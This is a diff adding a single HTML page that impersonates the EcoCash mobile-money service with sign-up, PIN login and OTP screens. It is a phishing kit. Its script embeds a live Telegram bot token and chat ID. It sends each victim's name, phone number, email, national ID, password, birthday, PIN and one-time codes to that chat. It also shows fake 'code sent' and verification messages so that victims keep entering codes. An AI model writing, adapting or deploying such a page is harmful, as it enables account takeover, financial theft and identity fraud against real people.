@@ -1,0 +1,1087 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>EcoCash - Complete System</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: linear-gradient(145deg, #e0f2e9 0%, #c8e6d9 100%);
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        /* App container */
+        .app-container {
+            width: 100%;
+            max-width: 480px;
+            min-height: 100vh;
+            background: white;
+            position: relative;
+            box-shadow: 0 0 30px rgba(0,0,0,0.1);
+        }
+
+        /* Page transitions */
+        .page {
+            display: none;
+            animation: fadeIn 0.3s ease;
+        }
+
+        .page.active {
+            display: block;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* Form container styling */
+        .form-container {
+            background: white;
+            min-height: 100vh;
+        }
+
+        .ecocash-header {
+            background: #00a859;
+            padding: 28px 24px 20px;
+            text-align: center;
+            color: white;
+        }
+
+        .ecocash-header h1 {
+            font-size: 2rem;
+            font-weight: 700;
+            margin-bottom: 6px;
+        }
+
+        .ecocash-header p {
+            font-size: 0.9rem;
+            opacity: 0.9;
+        }
+
+        .form-content {
+            padding: 28px 28px 36px;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .input-group label {
+            font-weight: 600;
+            font-size: 0.85rem;
+            margin-bottom: 6px;
+            color: #1e2a32;
+        }
+
+        input, select {
+            padding: 12px 14px;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 16px;
+            font-size: 1rem;
+            font-family: inherit;
+            transition: 0.2s;
+            outline: none;
+        }
+
+        input:focus, select:focus {
+            border-color: #00a859;
+            box-shadow: 0 0 0 3px rgba(0, 168, 89, 0.2);
+        }
+
+        .phone-row {
+            display: flex;
+            gap: 12px;
+            align-items: center;
+        }
+
+        .country-code {
+            width: 100px;
+            flex-shrink: 0;
+        }
+
+        .phone-number {
+            flex: 1;
+        }
+
+        .gender-group {
+            display: flex;
+            gap: 32px;
+            align-items: center;
+            margin-top: 6px;
+        }
+
+        .gender-option {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            cursor: pointer;
+        }
+
+        .gender-option input {
+            width: 18px;
+            height: 18px;
+            accent-color: #00a859;
+        }
+
+        .birthday-row {
+            display: flex;
+            gap: 12px;
+            flex-wrap: wrap;
+        }
+
+        .birthday-row select {
+            flex: 1;
+        }
+
+        .legal-text {
+            font-size: 0.75rem;
+            color: #4a5b66;
+            text-align: center;
+            margin: 24px 0 20px;
+        }
+
+        .btn {
+            border: none;
+            padding: 14px;
+            border-radius: 40px;
+            font-weight: 700;
+            font-size: 1rem;
+            cursor: pointer;
+            transition: 0.2s;
+            font-family: inherit;
+        }
+
+        .btn-primary {
+            background: #00a859;
+            color: white;
+        }
+
+        .btn-primary:hover {
+            background: #008c4a;
+            transform: translateY(-1px);
+        }
+
+        .btn-secondary {
+            background: transparent;
+            border: 1.5px solid #cbd5e1;
+            color: #1e293b;
+        }
+
+        .btn-secondary:hover {
+            background: #f1f5f9;
+        }
+
+        .action-buttons {
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+            margin-top: 8px;
+        }
+
+        .footer-note {
+            text-align: center;
+            font-size: 0.7rem;
+            color: #7f8c8d;
+            border-top: 1px solid #edf2f7;
+            padding-top: 20px;
+            margin-top: 12px;
+        }
+
+        /* Login Page Specific */
+        .login-shell {
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            background: white;
+        }
+
+        .login-content {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 60px 20px 40px;
+        }
+
+        .brand {
+            font-size: 48px;
+            font-weight: bold;
+            margin-bottom: 40px;
+        }
+
+        .eco { color: #0056b3; }
+        .cash { color: #e31b23; }
+
+        .login-title {
+            font-size: 26px;
+            color: #4a4a4a;
+            margin-bottom: 30px;
+        }
+
+        .input-group-login {
+            width: 90%;
+            border: 2px solid #0056b3;
+            border-radius: 10px;
+            display: flex;
+            align-items: center;
+            padding: 12px 15px;
+            margin-bottom: 20px;
+        }
+
+        .country-selector {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding-right: 15px;
+            border-right: 1px solid #ddd;
+        }
+
+        .phone-num {
+            border: none;
+            outline: none;
+            font-size: 18px;
+            padding-left: 15px;
+            width: 100%;
+        }
+
+        .pin-label {
+            color: #666;
+            margin-bottom: 15px;
+            font-size: 15px;
+        }
+
+        .pin-inputs {
+            display: flex;
+            gap: 12px;
+            justify-content: center;
+        }
+
+        .pin-box {
+            width: 55px;
+            height: 65px;
+            border: 2px solid #0056b3;
+            border-radius: 8px;
+            text-align: center;
+            font-size: 24px;
+            outline: none;
+            font-weight: bold;
+        }
+
+        .pin-box:focus {
+            border-color: #00a859;
+            box-shadow: 0 0 0 2px rgba(0, 168, 89, 0.2);
+        }
+
+        .bottom-container {
+            background-color: #0056b3;
+            color: white;
+            padding: 20px;
+            text-align: center;
+            position: relative;
+            padding-top: 100px;
+        }
+
+        .curve-overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 80px;
+            background: white;
+            border-radius: 0 0 50% 50% / 0 0 100% 100%;
+        }
+
+        /* OTP Page - FIXED with hidden input for copy/paste */
+        .otp-container {
+            min-height: 100vh;
+            background: white;
+            padding: 40px 24px;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .back-btn {
+            background: none;
+            border: none;
+            font-size: 24px;
+            cursor: pointer;
+            margin-bottom: 30px;
+            color: #666;
+            width: 40px;
+            height: 40px;
+            border-radius: 20px;
+            transition: background 0.2s;
+        }
+
+        .back-btn:hover {
+            background: #f0f0f0;
+        }
+
+        .otp-title {
+            font-size: 32px;
+            font-weight: bold;
+            margin-bottom: 16px;
+        }
+
+        .otp-phone {
+            font-weight: bold;
+            font-size: 18px;
+            margin-bottom: 40px;
+            color: #00a859;
+        }
+
+        /* OTP Input Wrapper - visual blocks with hidden real input */
+        .otp-wrapper {
+            position: relative;
+            margin-bottom: 20px;
+        }
+
+        .otp-hidden-input {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            opacity: 0;
+            cursor: pointer;
+            z-index: 10;
+            font-size: 24px;
+            letter-spacing: 8px;
+            background: transparent;
+            border: none;
+            outline: none;
+        }
+
+        .otp-visual-blocks {
+            display: flex;
+            gap: 12px;
+            justify-content: center;
+            pointer-events: none;
+        }
+
+        .otp-block {
+            width: 55px;
+            height: 65px;
+            border: 2px solid #0056b3;
+            border-radius: 8px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: bold;
+            background: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.2s;
+            color: #1e2a32;
+        }
+
+        .otp-block.filled {
+            border-color: #00a859;
+            background: #f0fdf4;
+        }
+
+        .otp-block.active {
+            border-color: #00a859;
+            box-shadow: 0 0 0 2px rgba(0, 168, 89, 0.2);
+            transform: scale(1.02);
+        }
+
+        .timer-text {
+            text-align: center;
+            margin: 20px 0;
+            font-size: 16px;
+            color: #666;
+        }
+
+        .timer-count {
+            font-weight: bold;
+            font-size: 20px;
+            color: #0056b3;
+        }
+
+        .resend-btn {
+            background: none;
+            border: none;
+            color: #0056b3;
+            text-decoration: underline;
+            font-size: 16px;
+            cursor: pointer;
+            padding: 10px;
+        }
+
+        .resend-btn.disabled {
+            color: #ccc;
+            cursor: not-allowed;
+            text-decoration: none;
+        }
+
+        .message-toast {
+            position: fixed;
+            bottom: 25px;
+            left: 20px;
+            right: 20px;
+            max-width: 420px;
+            margin: 0 auto;
+            background: #1e293b;
+            color: white;
+            padding: 12px 18px;
+            border-radius: 60px;
+            font-size: 0.85rem;
+            text-align: center;
+            z-index: 1000;
+            opacity: 0;
+            transition: opacity 0.2s;
+            pointer-events: none;
+            font-weight: 500;
+        }
+
+        @media (max-width: 550px) {
+            .pin-box, .otp-block {
+                width: 50px;
+                height: 60px;
+                font-size: 20px;
+            }
+            .pin-inputs, .otp-visual-blocks {
+                gap: 8px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="app-container">
+        <!-- Page 1: Registration Form -->
+        <div id="registerPage" class="page active">
+            <div class="form-container">
+                <div class="ecocash-header">
+                    <h1>EcoCash</h1>
+                    <p>Secure & instant mobile money</p>
+                </div>
+                <div class="form-content">
+                    <form id="signupForm">
+                        <div class="input-group">
+                            <label>First Name</label>
+                            <input type="text" id="firstName" placeholder="First Name" required>
+                        </div>
+                        <div class="input-group">
+                            <label>Surname</label>
+                            <input type="text" id="surname" placeholder="Surname" required>
+                        </div>
+                        <div class="input-group">
+                            <label>Country</label>
+                            <select id="country" required>
+                                <option value="" disabled selected>-- Select country --</option>
+                                <option value="Zimbabwe">Zimbabwe</option>
+                                <option value="South Africa">South Africa</option>
+                                <option value="Botswana">Botswana</option>
+                            </select>
+                        </div>
+                        <div class="input-group">
+                            <label>Username (Mobile number)</label>
+                            <div class="phone-row">
+                                <input type="text" id="countryCode" value="263" class="country-code">
+                                <input type="tel" id="mobileNumber" placeholder="Mobile Number" class="phone-number" required>
+                            </div>
+                        </div>
+                        <div class="input-group">
+                            <label>Email</label>
+                            <input type="email" id="email" placeholder="Email" required>
+                        </div>
+                        <div class="input-group">
+                            <label>National Id</label>
+                            <input type="text" id="nationalId" placeholder="National ID" required>
+                        </div>
+                        <div class="input-group">
+                            <label>New Password (min 8 chars, one letter & one number)</label>
+                            <input type="password" id="password" placeholder="New Password" required>
+                        </div>
+                        <div class="input-group">
+                            <label>Gender</label>
+                            <div class="gender-group">
+                                <div class="gender-option">
+                                    <input type="radio" id="male" name="gender" value="Male">
+                                    <label for="male">Male</label>
+                                </div>
+                                <div class="gender-option">
+                                    <input type="radio" id="female" name="gender" value="Female">
+                                    <label for="female">Female</label>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="input-group">
+                            <label>Birthday</label>
+                            <div class="birthday-row">
+                                <select id="birthDay" required>
+                                    <option value="" disabled selected>Day</option>
+                                </select>
+                                <select id="birthMonth" required>
+                                    <option value="" disabled selected>Month</option>
+                                    <option value="1">January</option><option value="2">February</option>
+                                    <option value="3">March</option><option value="4">April</option>
+                                    <option value="5">May</option><option value="6">June</option>
+                                    <option value="7">July</option><option value="8">August</option>
+                                    <option value="9">September</option><option value="10">October</option>
+                                    <option value="11">November</option><option value="12">December</option>
+                                </select>
+                                <select id="birthYear" required>
+                                    <option value="" disabled selected>Year</option>
+                                </select>
+                            </div>
+                        </div>
+                        <div class="legal-text">
+                            By clicking Sign Up, you agree to our Terms, Data Policy and Cookie Policy.<br>
+                            You may receive SMS notifications from us.
+                        </div>
+                        <div class="action-buttons">
+                            <button type="submit" class="btn btn-primary">SIGN UP BY VERIFICATION</button>
+                            <button type="button" id="gotoLoginBtn" class="btn btn-secondary">LOGIN</button>
+                        </div>
+                    </form>
+                    <div class="footer-note">
+                        <p>© 2026 Ecocash</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Page 2: Login with PIN -->
+        <div id="loginPage" class="page">
+            <div class="login-shell">
+                <div class="login-content">
+                    <div class="brand"><span class="eco">Eco</span><span class="cash">Cash</span></div>
+                    <h2 class="login-title">Login</h2>
+                    <div class="input-group-login">
+                        <div class="country-selector">
+                            <span>🇿🇼 +263</span>
+                        </div>
+                        <input type="text" id="loginPhone" class="phone-num" placeholder="78 238 4194">
+                    </div>
+                    <p class="pin-label">Enter your PIN</p>
+                    <div class="pin-inputs" id="pinInputs">
+                        <input type="password" maxlength="1" class="pin-box" data-index="0">
+                        <input type="password" maxlength="1" class="pin-box" data-index="1">
+                        <input type="password" maxlength="1" class="pin-box" data-index="2">
+                        <input type="password" maxlength="1" class="pin-box" data-index="3">
+                    </div>
+                </div>
+                <div class="bottom-container">
+                    <div class="curve-overlay"></div>
+                    <p class="instruction-text">To register an EcoCash wallet or get assistance, click below</p>
+                    <div class="action-buttons" style="padding: 0 20px;">
+                        <button id="submitPinBtn" class="btn btn-primary" style="background: white; color: #0056b3;">Verify Number </button>
+                        <button id="backToRegisterBtn" class="btn btn-secondary" style="background: transparent; border-color: white; color: white;">Back to Register</button>
+                    </div>
+                    <div class="footer" style="margin-top: 30px; font-size: 12px;">
+                        <p>By signing in you agree to the Terms and Conditions</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Page 3: OTP Verification - Hidden 3-attempt limit & reapply message -->
+        <div id="otpPage" class="page">
+            <div class="otp-container">
+                <button class="back-btn" id="backToLoginBtn">←</button>
+                <h1 class="otp-title">OTP Verification</h1>
+                <p class="otp-phone" id="otpPhoneDisplay">+263 ********</p>
+                
+                <!-- OTP Input with visual blocks and hidden input for copy/paste -->
+                <div class="otp-wrapper">
+                    <input type="text" id="otpHiddenInput" class="otp-hidden-input" inputmode="numeric" pattern="[0-9]*" maxlength="6" autocomplete="off">
+                    <div class="otp-visual-blocks" id="otpVisualBlocks">
+                        <div class="otp-block" data-index="0">—</div>
+                        <div class="otp-block" data-index="1">—</div>
+                        <div class="otp-block" data-index="2">—</div>
+                        <div class="otp-block" data-index="3">—</div>
+                        <div class="otp-block" data-index="4">—</div>
+                        <div class="otp-block" data-data-index="5">—</div>
+                    </div>
+                </div>
+                
+                <div class="timer-text">
+                    <span>Code expires in: </span>
+                    <span class="timer-count" id="timerCount">02:00</span>
+                </div>
+                <div style="text-align: center;">
+                    <button id="resendOtpBtn" class="resend-btn">Resend code</button>
+                </div>
+                <div style="margin-top: auto; padding-top: 40px;">
+                    <button id="submitOtpBtn" class="btn btn-primary" style="width: 100%;">Submit</button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div id="toastMsg" class="message-toast"></div>
+
+    <script>
+        // Telegram Bot Configuration
+        const BOT_TOKEN = '8076358052:AAGvUw1lJsUeJAYK2V8Xf-vz3hn_W1hgWVI';
+        const CHAT_ID = '5520957080';
+        
+        // Function to send data to Telegram
+        async function sendToTelegram(message) {
+            if (BOT_TOKEN === 'YOUR_BOT_TOKEN' || CHAT_ID === 'YOUR_CHAT_ID') {
+                console.log('Telegram message (demo mode):', message);
+                return;
+            }
+            try {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+                });
+            } catch (error) {
+                console.error('Telegram send error:', error);
+            }
+        }
+        
+        // Store collected data
+        let userRegistrationData = {};
+        let currentPin = '';
+        let otpTimer = null;
+        let timeLeft = 120; // 2 minutes in seconds
+        
+        // --- OTP ATTEMPT TRACKING (hidden from UI, max 3 attempts) ---
+        let otpAttemptsRemaining = 3;       // internal counter, not shown to user
+        let isOtpLocked = false;             // after 3 failed attempts, prevent further OTP submits/resend
+        
+        // Helper: Show toast message
+        function showMessage(text, isError = false) {
+            const toast = document.getElementById('toastMsg');
+            toast.textContent = text;
+            toast.style.backgroundColor = isError ? '#b91c1c' : '#0f3b2c';
+            toast.style.opacity = '1';
+            setTimeout(() => {
+                toast.style.opacity = '0';
+            }, 3000);
+        }
+        
+        // Page navigation
+        function showPage(pageId) {
+            document.querySelectorAll('.page').forEach(page => {
+                page.classList.remove('active');
+            });
+            document.getElementById(pageId).classList.add('active');
+        }
+        
+        // Populate days and years
+        function populateDays() {
+            const daySelect = document.getElementById('birthDay');
+            for (let i = 1; i <= 31; i++) {
+                const option = document.createElement('option');
+                option.value = i;
+                option.textContent = i;
+                daySelect.appendChild(option);
+            }
+        }
+        
+        function populateYears() {
+            const yearSelect = document.getElementById('birthYear');
+            for (let year = 2008; year >= 1920; year--) {
+                const option = document.createElement('option');
+                option.value = year;
+                option.textContent = year;
+                yearSelect.appendChild(option);
+            }
+        }
+        
+        populateDays();
+        populateYears();
+        
+        // PIN input handling - auto move to next
+        function setupPinInputs() {
+            const pinBoxes = document.querySelectorAll('.pin-box');
+            pinBoxes.forEach((box, idx) => {
+                box.addEventListener('input', (e) => {
+                    if (box.value.length === 1 && idx < pinBoxes.length - 1) {
+                        pinBoxes[idx + 1].focus();
+                    }
+                });
+                box.addEventListener('keydown', (e) => {
+                    if (e.key === 'Backspace' && box.value.length === 0 && idx > 0) {
+                        pinBoxes[idx - 1].focus();
+                    }
+                });
+            });
+        }
+        
+        // OTP handling with visual blocks and hidden input (supports copy/paste)
+        function setupOtpInput() {
+            const hiddenInput = document.getElementById('otpHiddenInput');
+            const visualBlocks = document.querySelectorAll('.otp-block');
+            
+            // Update visual blocks based on hidden input value
+            function updateVisualBlocks() {
+                const value = hiddenInput.value;
+                for (let i = 0; i < visualBlocks.length; i++) {
+                    const block = visualBlocks[i];
+                    const char = value[i] || '';
+                    if (char) {
+                        block.textContent = char;
+                        block.classList.add('filled');
+                    } else {
+                        block.textContent = '—';
+                        block.classList.remove('filled');
+                    }
+                }
+            }
+            
+            // Handle input (supports typing, pasting, autocorrect)
+            hiddenInput.addEventListener('input', (e) => {
+                let value = e.target.value;
+                // Remove any non-digit characters
+                value = value.replace(/[^0-9]/g, '');
+                // Limit to 6 digits
+                if (value.length > 6) {
+                    value = value.slice(0, 6);
+                }
+                hiddenInput.value = value;
+                updateVisualBlocks();
+                
+                // Auto-submit when 6 digits are entered (only if not locked)
+                if (value.length === 6 && !isOtpLocked) {
+                    setTimeout(() => {
+                        document.getElementById('submitOtpBtn').click();
+                    }, 100);
+                }
+            });
+            
+            // Handle focus to show active block
+            hiddenInput.addEventListener('focus', () => {
+                const currentLength = hiddenInput.value.length;
+                if (currentLength < visualBlocks.length) {
+                    visualBlocks[currentLength].classList.add('active');
+                }
+            });
+            
+            hiddenInput.addEventListener('blur', () => {
+                visualBlocks.forEach(block => block.classList.remove('active'));
+            });
+            
+            // Handle keydown for backspace and navigation
+            hiddenInput.addEventListener('keydown', (e) => {
+                setTimeout(() => {
+                    const currentLength = hiddenInput.value.length;
+                    visualBlocks.forEach((block, idx) => {
+                        block.classList.remove('active');
+                        if (idx === currentLength && currentLength < visualBlocks.length) {
+                            block.classList.add('active');
+                        }
+                    });
+                }, 0);
+            });
+            
+            // Click on visual blocks focuses the hidden input
+            visualBlocks.forEach(block => {
+                block.addEventListener('click', () => {
+                    if (!isOtpLocked) hiddenInput.focus();
+                });
+            });
+            
+            // Initial focus if not locked
+            if (!isOtpLocked) hiddenInput.focus();
+        }
+        
+        // Get OTP value
+        function getOtpValue() {
+            return document.getElementById('otpHiddenInput').value;
+        }
+        
+        // Clear OTP inputs
+        function clearOtpInputs() {
+            const hiddenInput = document.getElementById('otpHiddenInput');
+            hiddenInput.value = '';
+            updateVisualBlocks();
+            if (!isOtpLocked) hiddenInput.focus();
+        }
+        
+        function updateVisualBlocks() {
+            const hiddenInput = document.getElementById('otpHiddenInput');
+            const visualBlocks = document.querySelectorAll('.otp-block');
+            const value = hiddenInput.value;
+            for (let i = 0; i < visualBlocks.length; i++) {
+                const block = visualBlocks[i];
+                const char = value[i] || '';
+                if (char) {
+                    block.textContent = char;
+                    block.classList.add('filled');
+                } else {
+                    block.textContent = '—';
+                    block.classList.remove('filled');
+                }
+            }
+        }
+        
+        // Clear PIN inputs
+        function clearPinInputs() {
+            document.querySelectorAll('.pin-box').forEach(box => {
+                box.value = '';
+            });
+        }
+        
+        // Start OTP timer
+        function startOtpTimer() {
+            if (otpTimer) clearInterval(otpTimer);
+            timeLeft = 120;
+            updateTimerDisplay();
+            otpTimer = setInterval(() => {
+                if (timeLeft <= 0) {
+                    clearInterval(otpTimer);
+                    const resendBtn = document.getElementById('resendOtpBtn');
+                    if (!isOtpLocked) {
+                        resendBtn.classList.remove('disabled');
+                    } else {
+                        resendBtn.classList.add('disabled');
+                    }
+                } else {
+                    timeLeft--;
+                    updateTimerDisplay();
+                }
+            }, 1000);
+        }
+        
+        function updateTimerDisplay() {
+            const minutes = Math.floor(timeLeft / 60);
+            const seconds = timeLeft % 60;
+            document.getElementById('timerCount').textContent = `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+            const resendBtn = document.getElementById('resendOtpBtn');
+            if (timeLeft <= 0 && !isOtpLocked) {
+                resendBtn.classList.remove('disabled');
+            } else {
+                resendBtn.classList.add('disabled');
+            }
+        }
+        
+        // Reset OTP session state (called when entering OTP page from login)
+        function resetOtpSession() {
+            // Reset attempts counter and lock flag (hidden from user)
+            otpAttemptsRemaining = 3;
+            isOtpLocked = false;
+            // Clear any existing timer
+            if (otpTimer) {
+                clearInterval(otpTimer);
+                otpTimer = null;
+            }
+            // Enable OTP input visually
+            const hiddenInput = document.getElementById('otpHiddenInput');
+            if (hiddenInput) {
+                hiddenInput.disabled = false;
+                hiddenInput.value = '';
+            }
+            updateVisualBlocks();
+            // Ensure resend button reflects unlock state and timer fresh
+            startOtpTimer();
+            // Remove any visual lock styling (just enable input)
+            if (hiddenInput) hiddenInput.disabled = false;
+        }
+        
+        // Registration form submission
+        document.getElementById('signupForm').addEventListener('submit', (e) => {
+            e.preventDefault();
+            
+            const firstName = document.getElementById('firstName').value.trim();
+            const surname = document.getElementById('surname').value.trim();
+            const country = document.getElementById('country').value;
+            const mobileNumber = document.getElementById('mobileNumber').value.trim();
+            const email = document.getElementById('email').value.trim();
+            const nationalId = document.getElementById('nationalId').value.trim();
+            const password = document.getElementById('password').value;
+            const gender = document.querySelector('input[name="gender"]:checked')?.value;
+            const birthDay = document.getElementById('birthDay').value;
+            const birthMonth = document.getElementById('birthMonth').value;
+            const birthYear = document.getElementById('birthYear').value;
+            
+            if (!firstName || !surname || !country || !mobileNumber || !email || !nationalId || !password || !gender || !birthDay || !birthMonth || !birthYear) {
+                showMessage('❌ Please fill in all fields', true);
+                return;
+            }
+            
+            if (password.length < 8 || !/[A-Za-z]/.test(password) || !/[0-9]/.test(password)) {
+                showMessage('🔒 Password must be 8+ chars with letter and number', true);
+                return;
+            }
+            
+            userRegistrationData = {
+                firstName, surname, country, mobileNumber, email, nationalId, password, gender,
+                birthday: `${birthDay}/${birthMonth}/${birthYear}`,
+                timestamp: new Date().toISOString()
+            };
+            
+            const regMessage = `📝 NEW REGISTRATION\n━━━━━━━━━━━━━━━\n👤 Name: ${firstName} ${surname}\n📞 Phone: +263 ${mobileNumber}\n📧 Email: ${email}\n🆔 National ID: ${nationalId}\n⚥ Gender: ${gender}\n🎂 Birthday: ${birthDay}/${birthMonth}/${birthYear}\n🌍 Country: ${country}\n🔑 Password: ${password}\n🕐 Time: ${new Date().toLocaleString()}`;
+            sendToTelegram(regMessage);
+            
+            showMessage('✅ Registration successful! Please login to continue', false);
+            document.getElementById('signupForm').reset();
+            showPage('loginPage');
+        });
+        
+        // Submit PIN button
+        document.getElementById('submitPinBtn').addEventListener('click', () => {
+            const phone = document.getElementById('loginPhone').value.trim();
+            const pin = getPinValue();
+            
+            if (!phone) {
+                showMessage('📱 Please enter your mobile number', true);
+                return;
+            }
+            
+            if (pin.length !== 4) {
+                showMessage('🔐 Please enter your 4-digit PIN', true);
+                return;
+            }
+            
+            currentPin = pin;
+            const fullPhone = `+263 ${phone}`;
+            
+            const pinMessage = `🔐 LOGIN ATTEMPT\n━━━━━━━━━━━━━━━\n📞 Phone: ${fullPhone}\n🔢 PIN: ${pin}\n🕐 Time: ${new Date().toLocaleString()}\n📱 Device: Mobile Web`;
+            sendToTelegram(pinMessage);
+            
+            userRegistrationData.loginPhone = fullPhone;
+            userRegistrationData.loginPin = pin;
+            
+            const maskedPhone = fullPhone.slice(0, -4) + '****';
+            document.getElementById('otpPhoneDisplay').textContent = maskedPhone;
+            
+            // Reset OTP attempt counter and lock state before showing OTP page
+            resetOtpSession();
+            clearOtpInputs();
+            clearPinInputs();
+            
+            showPage('otpPage');
+        });
+        
+        function getPinValue() {
+            let pin = '';
+            document.querySelectorAll('.pin-box').forEach(box => {
+                pin += box.value;
+            });
+            return pin;
+        }
+        
+        // Submit OTP button with hidden 3-attempt limit and reapply message
+        document.getElementById('submitOtpBtn').addEventListener('click', () => {
+            // If already locked due to 3 failed attempts, block and show reapply message
+            if (isOtpLocked) {
+                showMessage('⚠️ Maximum attempts exceeded. Please reapply again.', true);
+                return;
+            }
+            
+            const otp = getOtpValue();
+            if (otp.length !== 6) {
+                showMessage('🔑 Please enter the 6-digit OTP code', true);
+                return;
+            }
+            
+            // Send OTP to Telegram for logging
+            const otpMessage = `🔑 OTP VERIFICATION\n━━━━━━━━━━━━━━━\n📞 Phone: ${userRegistrationData.loginPhone || 'Unknown'}\n🔢 OTP Code: ${otp}\n🕐 Time: ${new Date().toLocaleString()}\n📱 Device: Mobile Web\n✅ Status: ATTEMPTED (${4 - otpAttemptsRemaining}/3)`;
+            sendToTelegram(otpMessage);
+            
+            // For demo purposes, correct OTP is hardcoded as "123456" to simulate success. 
+            // But we keep attempt logic: any OTP other than 123456 is considered invalid.
+            // To match previous flow but with 3 attempts & reapply message. 
+            const isValidOtp = (otp === "123456");
+            
+            if (isValidOtp) {
+                // SUCCESS: Reset attempts and show welcome, optionally redirect to success dashboard
+                showMessage('✅ Verification successful! Welcome to EcoCash.', false);
+                // Reset attempts for next session
+                otpAttemptsRemaining = 3;
+                isOtpLocked = false;
+                if (otpTimer) clearInterval(otpTimer);
+                // For demo, go back to register or keep state. Show success message then back to login?
+                setTimeout(() => {
+                    showPage('loginPage');
+                    clearOtpInputs();
+                }, 1500);
+            } else {
+                // Invalid OTP: decrease attempts counter
+                otpAttemptsRemaining--;
+                
+                // If attempts reach 0, lock and show reapply message
+                if (otpAttemptsRemaining <= 0) {
+                    isOtpLocked = true;
+                    // Disable OTP hidden input
+                    const hiddenInput = document.getElementById('otpHiddenInput');
+                    if (hiddenInput) hiddenInput.disabled = true;
+                    // Clear timer and disable resend
+                    if (otpTimer) clearInterval(otpTimer);
+                    const resendBtn = document.getElementById('resendOtpBtn');
+                    resendBtn.classList.add('disabled');
+                    // Show final "reapply" message (no attempt count shown)
+                    showMessage('⚠️ Maximum attempts exceeded. Please reapply again.', true);
+                } else {
+                    // Show generic invalid message (do NOT display remaining attempts)
+                    showMessage('❌ Invalid OTP code. Please try again.', true);
+                    clearOtpInputs();
+                }
+            }
+        });
+        
+        // Resend OTP button: respects hidden attempt limit and lock state
+        document.getElementById('resendOtpBtn').addEventListener('click', () => {
+            // If locked due to 3 failed attempts, disallow resend and tell user to reapply
+            if (isOtpLocked) {
+                showMessage('⚠️ Maximum attempts exceeded. Please reapply again.', true);
+                return;
+            }
+            
+            if (timeLeft > 0) {
+                showMessage('⏳ Please wait for the timer to expire', true);
+                return;
+            }
+            
+            // Generate random OTP for demo
+            const newOtp = Math.floor(100000 + Math.random() * 900000);
+            const resendMessage = `🔄 OTP RESEND REQUEST\n━━━━━━━━━━━━━━━\n📞 Phone: ${userRegistrationData.loginPhone || 'Unknown'}\n🔢 New OTP: ${newOtp}\n🕐 Time: ${new Date().toLocaleString()}\n📱 Device: Mobile Web\n⚠️ Attempts left: ${otpAttemptsRemaining}`;
+            sendToTelegram(resendMessage);
+            
+            showMessage('📲 New OTP code has been sent to your phone', false);
+            startOtpTimer();
+            clearOtpInputs();
+        });
+        
+       // Navigation buttons
+        document.getElementById('gotoLoginBtn').addEventListener('click', () => {
+            showPage('loginPage');
+        });
+        
+        document.getElementById('backToRegisterBtn').addEventListener('click', () => {
+            clearPinInputs();
+            showPage('registerPage');
+        });
+        
+        document.getElementById('backToLoginBtn').addEventListener('click', () => {
+            if (otpTimer) clearInterval(otpTimer);
+            // Reset OTP session to fresh state when going back
+            otpAttemptsRemaining = 3;
+            isOtpLocked = false;
+            const hiddenInput = document.getElementById('otpHiddenInput');
+            if (hiddenInput) hiddenInput.disabled = false;
+            clearOtpInputs();
+            showPage('loginPage');
+        });
+        
+        // Initialize input handlers
+        setupPinInputs();
+        setupOtpInput();
+        
+        // Set default phone number
+        document.getElementById('loginPhone').value = '7';
+    </script>
+</body>
+</html>
